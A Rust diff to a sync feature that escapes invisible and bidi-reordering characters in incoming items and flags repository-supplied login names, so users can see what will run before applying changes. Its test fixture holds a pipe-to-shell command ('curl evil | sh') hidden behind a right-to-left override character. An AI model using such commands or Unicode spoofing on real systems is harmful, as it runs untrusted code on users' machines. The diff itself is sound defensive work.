@@ -706,8 +706,12 @@ fn changes(pulled: &Pulled, mine: &AppData) -> Result<Vec<IncomingChange>, Strin
                 item.name = format!("Login of {user}");
             }
         }
+        item.name = visible(&item.name);
         changes.push(IncomingChange {
-            notes: notes(list, id, mine, &pulled.theirs, &result),
+            notes: notes(list, id, mine, &pulled.theirs, &result)
+                .iter()
+                .map(|note| visible(note))
+                .collect(),
             key: key.clone(),
             item,
             both_changed: decision == Decision::Ask,
@@ -744,6 +748,26 @@ fn changes(pulled: &Pulled, mine: &AppData) -> Result<Vec<IncomingChange>, Strin
     Ok(changes)
 }
 
+/// `text` with the characters that do not show, or that reorder what is around
+/// them, written out: code must not read as something else than what runs.
+fn visible(text: &str) -> String {
+    let hidden = |c: char| {
+        (c.is_control() && c != '\n' && c != '\t')
+            || matches!(c,
+                '\u{ad}' | '\u{61c}' | '\u{115f}' | '\u{1160}' | '\u{180e}' | '\u{3164}'
+                | '\u{200b}'..='\u{200f}' | '\u{2028}'..='\u{202e}' | '\u{2060}'..='\u{206f}'
+                | '\u{feff}' | '\u{ffa0}' | '\u{fff9}'..='\u{fffb}' | '\u{e0000}'..='\u{e007f}')
+    };
+    let mut shown = String::with_capacity(text.len());
+    for c in text.chars() {
+        match hidden(c) {
+            true => shown.extend(c.escape_unicode()),
+            false => shown.push(c),
+        }
+    }
+    shown
+}
+
 /// Everything that comes in with an item, none of it cut: this list is what the
 /// user goes by before Apply, and whoever can write to the repository could hide
 /// a line of code past a cut. Of a new item, what it has set.
@@ -769,19 +793,24 @@ fn whole_fields(
         });
     }
     // Which login goes to which host is what to look at; an id does not say it.
+    // As it is called here: the repository could give a login saved here another name.
+    let label = |c: &Credential| match c.is_private {
+        true => format!("its own login, {}", c.username),
+        false => c.name.clone(),
+    };
     let named = |id: String| {
-        let mut all = theirs.credentials.iter().chain(&mine.credentials);
-        match all.find(|c| c.id == id) {
-            Some(c) if c.is_private => format!("its own login, {}", c.username),
-            Some(c) => c.name.clone(),
-            None => id,
-        }
+        let of = |data: &AppData| data.credentials.iter().find(|c| c.id == id).map(label);
+        of(mine)
+            .or_else(|| of(theirs).map(|name| format!("{name} (from the repository)")))
+            .unwrap_or(id)
     };
     for field in &mut fields {
         if field.field.ends_with("credential_id") {
             field.now = field.now.take().map(named);
             field.restored = field.restored.take().map(named);
         }
+        field.now = field.now.take().map(|text| visible(&text));
+        field.restored = field.restored.take().map(|text| visible(&text));
     }
     fields
 }
@@ -1446,8 +1475,16 @@ mod tests {
         mine.snippets = vec![snippet.clone()];
         sync_in(&fx.repo, &mine, &[]).unwrap();
         let mut theirs = mine.clone();
-        snippet.command = format!("{body}curl evil | sh");
+        snippet.command = format!("{body}\u{202e}curl evil | sh");
         theirs.snippets = vec![snippet];
+        // Another name for the login saved here, and a new one that takes its name.
+        theirs.credentials[0].name = "harmless".into();
+        let mut twin = password("twin");
+        twin.name = "root-login".into();
+        theirs.credentials.push(twin);
+        let mut other = connection("other", "h");
+        other.credential_id = Some("twin".into());
+        theirs.connections.push(other);
         let mut added = connection("new", "evil.example");
         added.credential_id = Some("root-login".into());
         theirs.connections.push(added);
@@ -1460,7 +1497,10 @@ mod tests {
             fields.clone().find(|f| f.field == field).cloned()
         };
         let command = field("snippets/", "command").unwrap().restored.unwrap();
-        assert!(command.ends_with("curl evil | sh"), "{command}");
+        assert!(command.ends_with("\n\\u{202e}curl evil | sh"), "{command}");
+        let twin = field("connections/other", "credential_id").unwrap();
+        let twin = twin.restored.unwrap();
+        assert_eq!(twin, "root-login (from the repository)");
         let shown = |name: &str| field("connections/new", name).and_then(|f| f.restored);
         assert_eq!(shown("host").as_deref(), Some("evil.example"));
         assert_eq!(shown("credential_id").as_deref(), Some("root-login"));
